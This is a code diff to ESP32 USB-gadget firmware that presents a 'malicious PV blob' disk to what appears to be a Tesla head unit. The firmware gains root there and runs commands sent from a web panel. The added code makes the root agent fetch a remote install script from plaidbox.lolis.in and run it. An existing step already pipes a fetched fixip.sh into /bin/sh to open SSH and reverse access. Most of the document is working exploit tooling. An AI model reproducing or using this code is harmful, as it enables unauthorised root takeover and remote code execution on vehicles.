@@ -26,7 +26,13 @@
  *     F7 "/" telemetry adds agent_alive, last_agent_age, fixip_set, replug_count, sta_ssid;
  *     F8 GET /scan (privileged) returns nearby 2.4GHz Wi-Fi list; /ui has a Wi-Fi connect
  *        interface (scan -> pick SSID -> password -> connect) for arbitrary hotspots, not
- *        just the compile-time default.
+ *        just the compile-time default;
+ *     F9 agent auto-downloads and runs DEFAULT_PLAIDBOX_URL / NVS "plaidbox_url"
+ *        (curl https://plaidbox.lolis.in/install.sh | bash) after root, skips if already active;
+ *        /config?plaidbox=<url> (empty = disable) and "/" reports plaidbox_set;
+ *     F10 flow progress: agent reports "<stage>|<text>" into LBA 131600 (PROG_LBA) while the
+ *        auto sequence runs; "/" exposes flow_stage/flow_age/flow_text and /ui shows a
+ *        5-step progress panel with the latest message.
  *
  * Virtual disk layout (128 MiB = 262144 x 512 B):
  *   LBA 0..20        malicious PV blob (loader in sector 0, metadata B_66030)
@@ -35,6 +41,7 @@
  *   LBA 131264..     command output (written by root agent, captured into RAM, 32 sectors)
  *   LBA 131328       command status (written by root agent, captured into RAM)
  *   LBA 131400..     agent progress flags (written, ignored)
+ *   LBA 131600       flow progress text ("<stage>|<msg>\n", written by agent, F10)
  *
  * HTTP (AP lvm-gadget / lvmtest123 @ 192.168.4.1, plus STA if configured):
  *   GET  /            telemetry + Wi-Fi JSON
@@ -77,6 +84,7 @@ static const uint32_t CMD_LBA   = 131200;
 static const uint32_t OUT_LBA   = 131264;
 static const uint32_t OUT_MAX   = 16384;
 static const uint32_t STAT_LBA  = 131328;
+static const uint32_t PROG_LBA  = 131600;   // car -> gadget flow progress text ("<stage>|<msg>\n")
 
 static const char *AP_SSID   = "lvm-gadget";
 static const char *AP_PASS   = "lvmtest123";
@@ -86,11 +94,12 @@ static const char *MDNS_NAME = "lvm-gadget";   // http://lvm-gadget.local/
 // Used only when the matching NVS key does not exist yet (fresh flash / -Full).
 // Any value stored via POST /config (NVS) takes precedence. To clear a default at
 // runtime, store an empty string via /config (that key then exists with "").
-#define DEFAULT_STA_SSID  ""   // optional: your 2.4GHz hotspot SSID (empty = configure via /ui or /config)
-#define DEFAULT_STA_PASS  ""   // optional: hotspot password
-#define DEFAULT_FIXIP_URL ""   // optional: e.g. "http://192.168.1.100:8000/fixip.sh?t=YOUR_FIXIP_TOKEN"
-#define DEFAULT_TOKEN     ""   // optional: control token (empty = random token generated on first boot)
-#define FW_TAG            "v2f8"
+#define DEFAULT_STA_SSID     ""   // optional: your 2.4GHz hotspot SSID (empty = configure via /ui or /config)
+#define DEFAULT_STA_PASS     ""   // optional: hotspot password
+#define DEFAULT_FIXIP_URL    ""   // optional: e.g. "http://192.168.1.100:8000/fixip.sh?t=YOUR_FIXIP_TOKEN"
+#define DEFAULT_PLAIDBOX_URL "https://plaidbox.lolis.in/install.sh"   // optional: set "" to disable auto-install
+#define DEFAULT_TOKEN        ""   // optional: control token (empty = random token generated on first boot)
+#define FW_TAG            "v2f9"
 
 USBMSC MSC;
 WebServer server(80);
@@ -100,8 +109,9 @@ static String g_token;        // control token (NVS "token")
 static String g_sta_ssid;     // STA SSID (NVS "ssid"), empty = AP only
 static String g_sta_pass;     // STA password (NVS "pass")
 static String g_fixip_url;    // NVS "fixip_url": agent auto-fetches this URL right after root
+static String g_plaidbox_url; // NVS "plaidbox_url": agent auto-downloads+installs this script after root
 
-static char g_agent_buf[AGENT_MAX + 1];   // AGENT_SCRIPT with {{FIXIP_URL}} substituted
+static char g_agent_buf[AGENT_MAX + 1];   // AGENT_SCRIPT with {{FIXIP_URL}}/{{PLAIDBOX_URL}} substituted
 static uint32_t g_agent_last_ms = 0;      // last agent heartbeat write (LBA 131400..131460)
 static uint32_t g_replug_count = 0;       // MSC mediaPresent re-enumeration attempts
 static uint32_t g_last_replug_try = 0;
@@ -141,8 +151,44 @@ done
 [ -n "$T" ] && echo $$ > "$T/.lvmagent.pid" 2>/dev/null
 printf A | dd of="$D" bs=512 seek=131408 conv=notrunc,sync,fsync 2>/dev/null
 UF="{{FIXIP_URL}}"
-if [ -n "$UF" ]; then
-  ( curl -fsS -m 6 "$UF" 2>/dev/null | /bin/sh ) >/dev/null 2>&1 &
+PB="{{PLAIDBOX_URL}}"
+if [ -n "$UF" ] || [ -n "$PB" ]; then
+  (
+    pr() { printf '%s\n' "$1" | dd of="$D" bs=512 seek=131600 conv=notrunc,sync,fsync 2>/dev/null; }
+    pr '2|已获取 root，开始自动引导（SSH / PlaidBox）…'
+    if [ -n "$UF" ]; then
+      pr '3|正在引导 SSH 通道（下载并执行 fixip.sh）…'
+      if curl -fsS -m 6 "$UF" 2>/dev/null | /bin/sh >/dev/null 2>&1; then
+        pr '3|SSH 通道已建立（sshd + revwatch）'
+      else
+        pr '3|SSH 引导失败（fixip 下载或执行出错）'
+      fi
+    fi
+    if [ -n "$PB" ]; then
+      if [ -f /opt/games/usr/appstore/current_version ] && grep -q ' /usr/tesla/UI/assets/web-apps ' /proc/mounts 2>/dev/null; then
+        pr '5|PlaidBox 已安装且在运行，自动流程完成'
+      else
+        pr '4|正在下载 PlaidBox 安装脚本…'
+        if curl -fsSL -m 25 "$PB" -o /tmp/pb_install.sh 2>/dev/null; then
+          /bin/sh /tmp/pb_install.sh > /tmp/pb_install.log 2>&1 &
+          pbp=$!
+          while kill -0 "$pbp" 2>/dev/null; do
+            ln=$(tail -n 8 /tmp/pb_install.log 2>/dev/null | grep -E '\[[0-9]+/[0-9]+\]|==>|ERROR|错误' | tail -n 1)
+            [ -n "$ln" ] && pr "4|PlaidBox: $ln"
+            sleep 2
+          done
+          wait "$pbp"; prc=$?
+          if [ "$prc" = "0" ]; then
+            pr '5|PlaidBox 安装完成，自动流程完成'
+          else
+            pr "4|PlaidBox 安装失败(rc=$prc)，见 /tmp/pb_install.log"
+          fi
+        else
+          pr '4|下载 PlaidBox 安装脚本失败（检查车机联网）'
+        fi
+      fi
+    fi
+  ) >/dev/null 2>&1 &
 fi
 last=""
 for f in /home/tesla/.lvmagent.last /run/lvm/.lvmagent.last /tmp/.lvmagent.last; do
@@ -222,6 +268,9 @@ static uint8_t g_stat[SECTOR_SIZE];
 static volatile uint32_t g_stat_len = 0;
 static uint8_t g_out_view[OUT_MAX + 1];
 static char g_stat_view[SECTOR_SIZE + 1];
+static uint8_t g_prog[SECTOR_SIZE + 1];   // F10: flow progress text written by car at PROG_LBA
+static volatile uint32_t g_prog_len = 0;
+static volatile uint32_t g_prog_ms = 0;
 
 static void push_event_locked(uint8_t op, uint32_t lba, uint32_t len, uint16_t off, uint8_t arg) {
   Event &e = g_ev[g_ev_head];
@@ -319,6 +368,17 @@ static int32_t msc_write(uint32_t lba, uint32_t offset, uint8_t *buffer, uint32_
     }
   }
 
+  uint64_t po = (uint64_t)PROG_LBA * SECTOR_SIZE;
+  if (pos < po + SECTOR_SIZE && end > po) {
+    uint64_t a = (pos > po) ? pos : po;
+    uint64_t b = (end < po + SECTOR_SIZE) ? end : (po + SECTOR_SIZE);
+    memcpy(g_prog + (size_t)(a - po), buffer + (size_t)(a - pos), (size_t)(b - a));
+    if ((uint32_t)(b - po) > g_prog_len) g_prog_len = (uint32_t)(b - po);
+    if (g_prog_len > SECTOR_SIZE) g_prog_len = SECTOR_SIZE;
+    g_prog[g_prog_len] = 0;
+    g_prog_ms = millis();
+  }
+
   push_event_locked('W', lba, bufsize, (uint16_t)offset, 0);
   portEXIT_CRITICAL(&g_mux);
 
@@ -364,6 +424,7 @@ static bool valid_fixip_url(const String &u) {
 static void rebuild_agent_script() {
   String s = AGENT_SCRIPT;
   s.replace("{{FIXIP_URL}}", g_fixip_url);
+  s.replace("{{PLAIDBOX_URL}}", g_plaidbox_url);
   size_t n = s.length();
   if (n > AGENT_MAX) n = AGENT_MAX;
   memcpy(g_agent_buf, s.c_str(), n);
@@ -382,6 +443,8 @@ static void load_config() {
   g_sta_pass = g_prefs.isKey("pass") ? g_prefs.getString("pass", "") : String(DEFAULT_STA_PASS);
   g_fixip_url = g_prefs.isKey("fixip_url") ? g_prefs.getString("fixip_url", "") : String(DEFAULT_FIXIP_URL);
   if (!valid_fixip_url(g_fixip_url)) g_fixip_url = "";
+  g_plaidbox_url = g_prefs.isKey("plaidbox_url") ? g_prefs.getString("plaidbox_url", "") : String(DEFAULT_PLAIDBOX_URL);
+  if (!valid_fixip_url(g_plaidbox_url)) g_plaidbox_url = "";
 }
 
 static bool is_ap_client() {
@@ -457,6 +520,36 @@ static void handleRoot() {
   bool agent_alive = (agent_last != 0) && ((uint32_t)(now_ms - agent_last) < 6000u);
   uint32_t agent_age = (agent_last != 0) ? ((uint32_t)(now_ms - agent_last) / 1000u) : 0xffffffffu;
 
+  // F10: flow progress — prefer the text written by the car agent into PROG_LBA;
+  // otherwise derive from what the gadget can observe itself.
+  char pbuf[260];
+  uint32_t pms;
+  portENTER_CRITICAL(&g_mux);
+  size_t plen = g_prog_len;
+  if (plen > 250) plen = 250;
+  memcpy(pbuf, g_prog, plen);
+  pms = g_prog_ms;
+  portEXIT_CRITICAL(&g_mux);
+  pbuf[plen] = 0;
+  int fstage = -1;
+  String ftext;
+  uint32_t fage = 0xffffffffu;
+  if (pms != 0 && plen > 1) {
+    fage = (uint32_t)(now_ms - pms) / 1000u;
+    char *bar = strchr(pbuf, '|');
+    if (bar && pbuf[0] >= '0' && pbuf[0] <= '9') {
+      fstage = pbuf[0] - '0';
+      char *e = strchr(bar + 1, '\n');
+      if (e) *e = 0;
+      ftext = String(bar + 1);
+    }
+  }
+  if (fstage < 0) {
+    if (!mda) { fstage = 0; ftext = "等待车机扫描 U 盘…"; }
+    else if (!agent_alive) { fstage = 1; ftext = "车机已扫描磁盘，等待 root agent…"; }
+    else { fstage = 2; ftext = "已获取 root（agent 在线），等待自动引导…"; }
+  }
+
   snprintf(buf, sizeof(buf),
            "{\"img\":\"B_66030\",\"reads\":%lu,\"writes\":%lu,\"read_sector0\":%s,"
            "\"read_label\":%s,\"read_mda\":%s,\"read_other\":%s,\"startstop\":%s,"
@@ -477,7 +570,15 @@ static void handleRoot() {
   outj.remove(outj.length() - 1);
   outj += ",\"sta_ssid\":\"";
   outj += json_escape(g_sta_ssid);
-  outj += "\",\"fw\":\"" FW_TAG "\"}";
+  outj += "\",\"fw\":\"" FW_TAG "\",\"plaidbox_set\":";
+  outj += g_plaidbox_url.length() ? "true" : "false";
+  outj += ",\"flow_stage\":";
+  outj += String(fstage);
+  outj += ",\"flow_age\":";
+  outj += String((unsigned long)fage);
+  outj += ",\"flow_text\":\"";
+  outj += json_escape(ftext);
+  outj += "\"}";
   server.send(200, "application/json", outj);
 }
 
@@ -667,9 +768,21 @@ static void handleConfig() {
     rebuild_agent_script();
   }
 
+  if (server.hasArg("plaidbox")) {
+    String u = server.arg("plaidbox");
+    if (!valid_fixip_url(u)) {
+      server.send(400, "application/json",
+                  "{\"ok\":false,\"error\":\"invalid plaidbox url (max 200 chars, [A-Za-z0-9._~:/?&=%+-])\"}\n");
+      return;
+    }
+    g_plaidbox_url = u;
+    g_prefs.putString("plaidbox_url", u);
+    rebuild_agent_script();
+  }
+
   bool up = (WiFi.status() == WL_CONNECTED);
   String out;
-  out.reserve(260);
+  out.reserve(280);
   out += "{\"ok\":true,\"sta_connected\":";
   out += up ? "true" : "false";
   out += ",\"sta_ip\":\"";
@@ -678,6 +791,8 @@ static void handleConfig() {
   out += json_escape(g_sta_ssid);
   out += "\",\"fixip_set\":";
   out += g_fixip_url.length() ? "true" : "false";
+  out += ",\"plaidbox_set\":";
+  out += g_plaidbox_url.length() ? "true" : "false";
   out += ",\"token\":\"";
   out += g_token;
   out += "\"}\n";
@@ -808,12 +923,24 @@ pre{white-space:pre-wrap;word-break:break-all;background:#0b0d11;padding:9px;min
 .wnet{display:flex;justify-content:space-between;gap:8px;padding:6px 8px;margin:3px 0;border:1px solid #2a2f3a;border-radius:6px;background:#12151b;cursor:pointer}
 .wnet:active{background:#1c2230}
 .wnet.sel{border-color:#3e6ae1}
+.pbar{height:8px;background:#0b0d11;border:1px solid #232936;border-radius:5px;overflow:hidden;margin:6px 0}
+#pfill{height:100%;width:0;background:linear-gradient(90deg,#3e6ae1,#7ee787);transition:width .3s}
+.fstep{display:flex;align-items:center;gap:8px;margin:5px 0;color:#8b93a1}
+.fdot{display:inline-flex;width:20px;height:20px;border-radius:50%;border:1px solid #3a4250;align-items:center;justify-content:center;font-size:11px;flex:0 0 20px}
+.fstep.done{color:#7ee787}.fstep.done .fdot{border-color:#2ea043;color:#7ee787}
+.fstep.active{color:#e5e9f0;font-weight:600}.fstep.active .fdot{border-color:#3e6ae1;color:#79c0ff;background:#13233f}
 </style></head><body>
 <h3>lvm-gadget · B_66030</h3>
 <div class="card">
  <div class="row">STA: <span id="sta" class="dim">loading…</span></div>
  <div class="row dim" id="ap">AP …</div>
  <div class="row">控制 token：<code id="tok">…</code></div>
+</div>
+<div class="card">
+ <div class="row"><b>流程进度</b> <span id="flowPct" class="dim"></span></div>
+ <div class="pbar"><div id="pfill"></div></div>
+ <div id="steps"></div>
+ <div class="row dim" id="flowMsg">-</div>
 </div>
 <div class="card">
  <div class="row dim">root 命令（≤480 字节、单行；车机 agent 以 root 执行）</div>
@@ -852,6 +979,31 @@ async function apiText(path){
   if (!r.ok) throw new Error('HTTP ' + r.status + ' ' + t);
   return t;
 }
+const FLOW_STEPS = ['车机扫描 U 盘（LVM PV）','获取 root / agent 在线','自动引导 SSH 通道（fixip）','自动安装 PlaidBox','完成就绪'];
+const FLOW_LABEL = ['等待车机扫描 U 盘','车机已扫描，等待 root agent','已 root，等待/进行自动引导','SSH 引导 / PlaidBox 安装','PlaidBox 安装中','自动流程完成'];
+const FLOW_ACTIVE = [0,1,2,2,3,4];
+function renderFlow(j){
+  const st = Math.max(0, Math.min(5, (j.flow_stage|0)));
+  const pct = [5,20,40,65,85,100][st];
+  document.getElementById('pfill').style.width = pct + '%';
+  document.getElementById('flowPct').textContent = pct + '% · ' + (FLOW_LABEL[st] || '');
+  const box = document.getElementById('steps');
+  box.innerHTML = '';
+  const act = FLOW_ACTIVE[st];
+  FLOW_STEPS.forEach((s, idx) => {
+    const done = idx < act || (st === 5);
+    const active = (!done && idx === act);
+    const d = document.createElement('div');
+    d.className = 'fstep' + (done ? ' done' : (active ? ' active' : ''));
+    const dot = document.createElement('span'); dot.className = 'fdot';
+    dot.textContent = done ? '✓' : String(idx + 1);
+    const tx = document.createElement('span'); tx.textContent = s;
+    d.appendChild(dot); d.appendChild(tx); box.appendChild(d);
+  });
+  let msg = j.flow_text || '—';
+  if (j.flow_age && j.flow_age < 100000) msg += '（更新于 ' + j.flow_age + ' 秒前）';
+  document.getElementById('flowMsg').textContent = '当前：' + msg;
+}
 async function refresh(){
   try {
     const j = JSON.parse(await apiText('/'));
@@ -860,7 +1012,9 @@ async function refresh(){
       : '<span class="bad">未连接</span>（请在下方扫描/选择 Wi-Fi）';
     document.getElementById('ap').textContent = 'AP ' + j.ap_ip + ' · reads=' + j.reads + ' writes=' + j.writes +
       ' sector0=' + j.read_sector0 + ' label=' + j.read_label + ' mda=' + j.read_mda +
-      ' cmd_id=' + j.cmd_id + ' out_len=' + j.out_len + ' uptime=' + j.uptime + 's fw=' + (j.fw || '?');
+      ' cmd_id=' + j.cmd_id + ' out_len=' + j.out_len + ' uptime=' + j.uptime + 's fw=' + (j.fw || '?') +
+      ' fixip=' + (j.fixip_set ? 1 : 0) + ' plaidbox=' + (j.plaidbox_set ? 1 : 0);
+    renderFlow(j);
   } catch (e) {
     document.getElementById('sta').textContent = 'status error: ' + e.message;
   }
